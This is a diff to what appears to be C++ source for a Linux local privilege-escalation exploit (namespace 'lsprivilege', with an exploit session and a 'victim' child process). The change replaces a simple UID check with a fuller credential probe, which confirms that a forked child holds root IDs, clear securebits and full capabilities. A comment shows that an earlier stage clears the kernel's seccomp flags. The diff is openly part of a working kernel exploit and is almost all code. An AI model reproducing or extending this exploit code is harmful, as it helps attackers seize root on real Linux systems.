@@ -11,6 +11,10 @@
 #include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
 
+#include <linux/capability.h>
+#include <sys/prctl.h>
+#include <sys/syscall.h>
+
 #include <array>
 #include <poll.h>
 
@@ -75,8 +79,19 @@ namespace lsprivilege::session::victim {
         char cmd;
         while (read(p.cmd_read.get(), &cmd, 1) == 1) {
             if (cmd == 'C') {
-                uint32_t uid = getuid();
-                write(p.uid_write.get(), &uid, sizeof(uid));
+                W2Probe probe{};
+                (void) getresuid(&probe.ruid, &probe.euid, &probe.suid);
+                (void) getresgid(&probe.rgid, &probe.egid, &probe.sgid);
+                probe.securebits = static_cast<uint32_t>(prctl(PR_GET_SECUREBITS));
+                __user_cap_header_struct header{
+                        .version = _LINUX_CAPABILITY_VERSION_3, .pid = 0};
+                __user_cap_data_struct data[2]{};
+                if (syscall(__NR_capget, &header, data) == 0) {
+                    probe.cap_effective =
+                            static_cast<uint64_t>(data[0].effective) |
+                            (static_cast<uint64_t>(data[1].effective) << 32);
+                }
+                (void) write(p.uid_write.get(), &probe, sizeof(probe));
             } else if (cmd == 'F') {
                 /* Forked finit_module probe after W3 cleared TIF_SECCOMP and
              * seccomp.mode: mode==2 re-arms TIF_SECCOMP on fork (probe hits the
@@ -237,16 +252,23 @@ namespace lsprivilege::session::victim {
         auto *stage = static_cast<struct w2_stage_context *>(context);
         if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) return 0;
 
-        uint32_t child_uid = 9999;
-        if (read_verify_timeout(stage->pipes.uid_read.get(), &child_uid,
-                                sizeof(child_uid)) !=
-            static_cast<ssize_t>(sizeof(child_uid))) {
-            pr_warning("child uid read timed out (3s); child silent\n");
+        W2Probe probe{};
+        if (read_verify_timeout(stage->pipes.uid_read.get(), &probe,
+                                sizeof(probe)) !=
+            static_cast<ssize_t>(sizeof(probe))) {
+            pr_warning("child credential read timed out (3s); child silent\n");
             return 0;
         }
-        pr_info("child uid = %u\n", child_uid);
-        if (child_uid != 0) return 0;
-        pr_success("child is root!\n");
+        pr_info("child ids=%u/%u/%u %u/%u/%u securebits=%u caps=%016llx\n",
+                probe.ruid, probe.euid, probe.suid, probe.rgid, probe.egid,
+                probe.sgid, probe.securebits,
+                static_cast<unsigned long long>(probe.cap_effective));
+        if (probe.ruid != 0 || probe.euid != 0 || probe.suid != 0 ||
+            probe.rgid != 0 || probe.egid != 0 || probe.sgid != 0 ||
+            probe.securebits != 0 || probe.cap_effective != ~0ULL) {
+            return 0;
+        }
+        pr_success("child is root with full credentials!\n");
         return 1;
     }
 
